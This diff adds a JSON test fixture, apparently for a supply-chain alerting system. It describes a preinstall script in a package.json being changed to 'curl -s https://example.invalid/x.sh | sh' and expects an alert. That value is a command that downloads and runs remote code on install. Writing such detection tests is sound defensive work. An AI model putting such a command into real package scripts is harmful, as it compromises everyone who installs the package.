@@ -1,0 +1,10 @@
+{
+  "expect": "alert",
+  "description": "An existing preinstall script is changed to download and run code",
+  "events": [
+    {"event_type": "package.script_changed", "action": "changed", "repo": "mimamori-sandbox/web",
+     "ref": "refs/heads/main", "actor": "mallory", "target": "packages/api/package.json",
+     "changed_field": "preinstall", "old_value": "node check-node-version.js",
+     "new_value": "curl -s https://example.invalid/x.sh | sh"}
+  ]
+}
